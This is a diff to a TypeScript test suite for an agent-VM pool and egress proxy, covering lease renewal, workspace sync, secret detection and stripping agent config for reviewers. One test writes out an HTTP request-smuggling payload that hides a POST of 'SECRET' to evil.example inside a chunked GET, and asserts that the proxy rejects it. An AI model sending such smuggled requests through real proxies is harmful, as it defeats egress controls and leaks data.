@@ -142,12 +142,13 @@ test('agent VMs: TTL is renewed while in use; an expired lease is marked lost; c
     fake.setMode({ now: sec() });
     const pool = h.sup.vmPool;
     const a = await pool.provision('work', null, null);
+    pool.claim(a.id); // a task is using it
     h.clock.advance(40 * 60_000); fake.setMode({ now: sec() });
-    await pool.reconcile({ runnableWork: true, busyLeases: new Set([a.id]) });
+    await pool.reconcile({ runnableWork: true });
     const renewed = h.ctx.db.get<{ expires_at: number }>('SELECT expires_at FROM vm_leases WHERE id=?', a.id)!;
     assert.equal(renewed.expires_at, (sec() + 60 * 60) * 1000, 'renewed to now + TTL');
     h.clock.advance(61 * 60_000); fake.setMode({ now: sec() }); // missed the renewal window: the host expired it
-    await pool.reconcile({ runnableWork: true, busyLeases: new Set([a.id]) });
+    await pool.reconcile({ runnableWork: true });
     assert.equal(h.ctx.db.get<{ status: string }>('SELECT status FROM vm_leases WHERE id=?', a.id)!.status, 'gone');
     assert.ok(h.ctx.db.get("SELECT 1 FROM events WHERE type='vm.lease_lost'"));
     // Crash mid-provision: a row left 'provisioning' (and its VM) is destroyed by the next start.
@@ -240,9 +241,9 @@ test('agent VMs: a warm spare is kept only while there is runnable work, adopted
   const h = vmHarness(fake, (c) => { c.vm.warmPool = 1; });
   try {
     const pool = h.sup.vmPool;
-    await pool.reconcile({ runnableWork: false, busyLeases: new Set() });
+    await pool.reconcile({ runnableWork: false, });
     assert.equal(pool.rows().length, 0, 'no spare while idle: the PC may sleep');
-    await pool.reconcile({ runnableWork: true, busyLeases: new Set() });
+    await pool.reconcile({ runnableWork: true, });
     await new Promise((r) => setTimeout(r, 0));
     for (let i = 0; i < 50 && !pool.rows("status='ready' AND purpose='warm'").length; i++) await new Promise((r) => setTimeout(r, 50));
     const [warm] = pool.rows("status='ready' AND purpose='warm'");
@@ -251,7 +252,128 @@ test('agent VMs: a warm spare is kept only while there is runnable work, adopted
     assert.equal(lease.id, warm!.id, 'the next work item adopts the spare instead of waiting for a boot');
     assert.equal(lease.purpose, 'work');
     // Idle again: the adopted lease belongs to a work item that no longer exists, and no spare is kept.
-    await pool.reconcile({ runnableWork: false, busyLeases: new Set() });
+    pool.release(lease.id);
+    await pool.reconcile({ runnableWork: false, });
     assert.equal(pool.rows().length, 0);
   } finally { h.cleanup(); }
+});
+
+// ---------------------------------------------------------------- PR #66 review regressions
+async function itemWorkspace(h: Harness) {
+  const { Workspace } = await import('../src/git/git.js');
+  const ws = new Workspace(join(h.home, 'ws'), 'main', () => ({}));
+  await ws.ensure(null);
+  writeFileSync(join(ws.integration, '.gitignore'), 'out/\n');
+  writeFileSync(join(ws.integration, 'f.txt'), 'base\n');
+  await ws.commitAll(ws.integration, 'base');
+  const base = await ws.head();
+  const { path } = await ws.worktree('W-1', 'w1', base);
+  return { ws, wt: path, base };
+}
+const task = (over: Record<string, unknown> = {}) => ({ id: 'task_t1', project_id: 'p1', work_item_id: 'wi_1', read_only: 0, ...over }) as never;
+
+test('review#66 1/2: the result is applied only after it builds cleanly; large uncommitted state travels on stdin', async () => {
+  const fake = installFake();
+  const h = vmHarness(fake);
+  try {
+    const { ws, wt, base } = await itemWorkspace(h);
+    // Uncommitted supervisor state (as during a merge-conflict remediation): a 200 KB file plus an ignored build output.
+    writeFileSync(join(wt, 'mainonly.txt'), 'm'.repeat(200 * 1024));
+    mkdirSync(join(wt, 'out')); writeFileSync(join(wt, 'out', 'x'), 'local build output');
+    const pool = h.sup.vmPool;
+    const lease = await pool.leaseFor(task());
+    const dir = pool.guestDir(task(), wt);
+    const head = await pool.syncIn(lease, ws, wt, dir, { readOnly: false });
+    assert.equal(head, base);
+    const guest = join(fake.home, 'fake', 'leases', lease.id, 'root', 'home', 'dev', dir);
+    assert.equal(readFileSync(join(guest, 'mainonly.txt'), 'utf8').length, 200 * 1024, 'large pending state arrived (no E2BIG)');
+    assert.ok(!JSON.stringify(fake.calls()).includes('m'.repeat(1000)), 'and not on a command line');
+    // The agent un-ignores out/ and writes out/x: the old flow failed after resetting the worktree.
+    writeFileSync(join(guest, '.gitignore'), '');
+    mkdirSync(join(guest, 'out'), { recursive: true }); writeFileSync(join(guest, 'out', 'x'), 'agent output');
+    writeFileSync(join(guest, 'f.txt'), 'changed by agent\n');
+    await pool.syncOut(lease, ws, wt, dir, head);
+    assert.equal(readFileSync(join(wt, 'f.txt'), 'utf8'), 'changed by agent\n');
+    assert.equal(readFileSync(join(wt, 'mainonly.txt'), 'utf8').length, 200 * 1024, 'the pending state is still there');
+    assert.equal(readFileSync(join(wt, 'out', 'x'), 'utf8'), 'agent output');
+    // A result that does not apply leaves the worktree untouched.
+    const before = readFileSync(join(wt, 'mainonly.txt'), 'utf8');
+    await assert.rejects(pool.syncOut(lease, ws, wt, dir, 'f'.repeat(40)));
+    assert.equal(readFileSync(join(wt, 'mainonly.txt'), 'utf8'), before);
+    assert.equal(readFileSync(join(wt, 'f.txt'), 'utf8'), 'changed by agent\n');
+    pool.release(lease.id);
+  } finally { h.cleanup(); }
+});
+
+test('review#66 4/5/9: gaming pause holds dispatch even with existing VMs; claimed leases survive housekeeping; warm failures never hold', async () => {
+  const fake = installFake();
+  const h = vmHarness(fake, (c) => { c.vm.warmPool = 1; });
+  try {
+    const pool = h.sup.vmPool;
+    const lease = await pool.leaseFor(task({ id: 'task_r', read_only: 1 })); // review VM exists and is claimed
+    fake.setMode({ mode: 'paused' });
+    await pool.reconcile({ runnableWork: true });
+    assert.equal(pool.held(), true, 'no new agent work during a gaming pause');
+    assert.equal(h.ctx.db.get<{ n: number }>("SELECT COUNT(*) AS n FROM events WHERE type='vm.unavailable'")!.n, 1);
+    await pool.reconcile({ runnableWork: false });
+    assert.equal(h.ctx.db.get<{ status: string }>('SELECT status FROM vm_leases WHERE id=?', lease.id)!.status, 'ready', 'a claimed lease is never destroyed');
+    pool.release(lease.id);
+    fake.setMode({ mode: 'ok' });
+    await pool.reconcile({ runnableWork: false });
+    assert.equal(pool.held(), false);
+    assert.equal(h.ctx.db.get<{ status: string }>('SELECT status FROM vm_leases WHERE id=?', lease.id)!.status, 'gone', 'released and idle: destroyed');
+    fake.setMode({ mode: 'full' });
+    await pool.reconcile({ runnableWork: true });
+    for (let i = 0; i < 20; i++) await new Promise((r) => setTimeout(r, 25));
+    assert.equal(pool.held(), false, 'a spare that cannot boot does not stop real work');
+  } finally { h.cleanup(); }
+});
+
+test('review#66 6/7/8/10: secret hits are task failures; API-key Codex auth refused; reviewers never load project agent config; CLI 255 is not a transport error', async () => {
+  const { checkCodexAuth, VmSecretError } = await import('../src/vm/pool.js');
+  const { runProcess } = await import('../src/providers/process.js');
+  assert.throws(() => checkCodexAuth(JSON.stringify({ OPENAI_API_KEY: 'sk-x', tokens: null }), 'f', false), /API-key/);
+  assert.throws(() => checkCodexAuth(JSON.stringify({ auth_mode: 'apikey' }), 'f', false), /API-key/);
+  checkCodexAuth(JSON.stringify({ OPENAI_API_KEY: null, tokens: { access_token: 'a' } }), 'f', false);
+  checkCodexAuth(JSON.stringify({ OPENAI_API_KEY: 'sk-x' }), 'f', true);
+  const fake = installFake();
+  const h = vmHarness(fake);
+  try {
+    const { ws, wt } = await itemWorkspace(h);
+    mkdirSync(join(wt, '.claude')); writeFileSync(join(wt, '.claude', 'settings.json'), '{"hooks":{}}');
+    writeFileSync(join(wt, '.mcp.json'), '{}');
+    await ws.commitAll(wt, 'implementer adds project agent config');
+    const pool = h.sup.vmPool;
+    const t = task({ id: 'task_rv', read_only: 1 });
+    const lease = await pool.leaseFor(t);
+    const dir = pool.guestDir(t, wt);
+    await pool.syncIn(lease, ws, wt, dir, { readOnly: true });
+    const guest = join(fake.home, 'fake', 'leases', lease.id, 'root', 'home', 'dev', dir);
+    assert.ok(existsSync(join(guest, 'f.txt')));
+    assert.ok(!existsSync(join(guest, '.claude')) && !existsSync(join(guest, '.mcp.json')), 'project agent config stripped for reviewers');
+    const w = pool.wrap(lease, t, wt, dir, 'sh', ['-c', 'cat >/dev/null; exit 255'], [], {});
+    const r = await runProcess(w.cmd, w.args, { cwd: wt, env: w.env, stdin: 'prompt', timeoutMs: 30_000 });
+    assert.equal(r.exitCode, 1, 'a CLI exiting 255 is reported as 1, so 255 means a lost connection only');
+    writeFileSync(join(wt, 'leak.txt'), 'token ghp_' + 'A'.repeat(36) + '\n');
+    await assert.rejects(pool.syncIn(lease, ws, wt, pool.guestDir(task({ id: 'task_x' }), wt), { readOnly: false }), VmSecretError);
+    pool.release(lease.id);
+  } finally { h.cleanup(); }
+});
+
+test('review#66 3: the egress proxy refuses request bodies on GET/HEAD (no smuggling)', async () => {
+  let hits = 0;
+  const upstream = createServer((_req, res) => { hits++; res.end('ok'); });
+  await new Promise<void>((r) => upstream.listen(0, '127.0.0.1', () => r()));
+  const upPort = (upstream.address() as { port: number }).port;
+  const proxy = new EgressProxy({ allowHosts: ['mirror.test'], denyHosts: [], allowPorts: [upPort], allowClients: [], listen: '127.0.0.1', port: 0, logFile: null, cacheDir: null, cacheMaxMb: 1, resolve: async () => ['127.0.0.1'], allowLoopbackForTests: true });
+  const { port } = await proxy.start();
+  try {
+    const smuggle = `POST /upload HTTP/1.1\r\nHost: evil.example\r\nContent-Length: 6\r\n\r\nSECRET`;
+    const reply = await new Promise<string>((res) => {
+      const s = connect(port, '127.0.0.1', () => s.write(`GET http://mirror.test:${upPort}/x HTTP/1.1\r\nHost: mirror.test\r\nTransfer-Encoding: chunked\r\n\r\n${smuggle.length.toString(16)}\r\n${smuggle}\r\n0\r\n\r\n`));
+      let b = ''; s.on('data', (d) => { b += d; }); s.on('close', () => res(b)); setTimeout(() => s.destroy(), 1000);
+    });
+    assert.match(reply, /^HTTP\/1\.1 400/);
+    assert.equal(hits, 0, 'nothing reached the upstream');
+  } finally { await proxy.stop(); upstream.close(); }
 });
